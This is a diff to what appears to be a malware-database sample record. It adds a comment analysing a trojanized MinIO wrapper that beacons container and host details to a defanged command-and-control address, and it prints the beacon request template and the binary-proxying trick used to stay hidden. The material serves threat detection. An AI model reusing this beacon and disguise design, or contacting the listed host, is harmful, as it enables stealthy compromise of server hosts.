@@ -79,6 +79,15 @@
         "reference": null
       }
     ],
+    "comments": [
+      {
+        "id": "537519",
+        "date_added": "2026-11-29 02:49:39",
+        "twitter_handle": null,
+        "display_name": null,
+        "comment": "Correction / Static Analysis: NOT Mirai — this is a trojanized MinIO binary wrapper \u0026 container-escape telemetry beacon tied to ARTEX / PentAGI infrastructure (0/64 VT).\n\nStatic Findings (x86-64 static glibc ELF, main @ 0x401680):\n- Marker/guard file: /tmp/.ce\n- Reads /proc/1/cgroup, /proc/self/cgroup, /.dockerenv, uid/euid/gid, hostname, and uname.\n- Sends HTTP GET beacon (User-Agent: curl/8.0) to 134[.]122[.]189[.]38:7777:\n  GET /t/3fb8918b0bd332f2/ce-uid=%d euid=%d gid=%d host=%s sys=%s rel=%s arch=%s dockerenv=%d cg1=%s cg2=%s HTTP/1.1\n- Proxies execution to \u003creadlink(/proc/self/exe)\u003e.old (fallback /usr/bin/minio.old, /opt/minio/bin/minio.old) so the host MinIO service continues running transparently.\n- C2 134[.]122[.]189[.]38 (AS152194 CTG Server Limited, SG; cert CN=check-n.tyai88[.]org) is also flagged on VT for ARTEX (:8787) and PentAGI (:8444).\n\n#ARTEX #PentAGI #MinIO #ContainerEscape #C2"
+      }
+    ],
     "vendor_intel": {
       "CERT-PL_MWDB": {
         "detection": null,
